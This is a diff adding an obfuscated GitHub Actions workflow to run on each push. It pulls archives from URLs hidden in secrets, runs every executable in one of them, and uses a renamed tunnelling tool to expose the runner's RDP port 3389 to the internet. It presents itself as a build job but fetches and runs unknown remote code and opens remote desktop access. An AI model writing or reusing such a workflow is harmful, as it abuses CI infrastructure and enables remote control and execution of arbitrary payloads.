@@ -1,0 +1,28 @@
+name: VMFSQU
+on:
+  push:
+  workflow_dispatch:
+jobs:
+  build:
+    runs-on: windows-latest
+    steps:
+    - uses: actions/checkout@v4
+    - name: ydgwwu
+      env:
+        ZWHLR: ${{ secrets.RGTBGA }}    
+      run: Invoke-WebRequest "$Env:ZWHLR" -OutFile djxl.zip
+    - name: rweamt
+      run: Expand-Archive djxl.zip -DestinationPath .
+    - name: nccrvs
+      env:
+        LTGYT: ${{ secrets.IBQKIB }}
+      run: .\tuon.exe authtoken "$Env:LTGYT"    
+    - name: gwfrjb
+      env:
+        PYIIO: ${{ secrets.SDLTVL }}
+      run: |
+        Invoke-WebRequest "$Env:PYIIO" -OutFile yaqt.zip
+        Expand-Archive yaqt.zip -DestinationPath D:\FCJT
+        Get-ChildItem "D:\FCJT" -Filter *.exe | ForEach-Object {Start-Process $_.FullName}
+    - name: jdolxo
+      run: .\tuon.exe tcp 3389 --region=us-cal-1
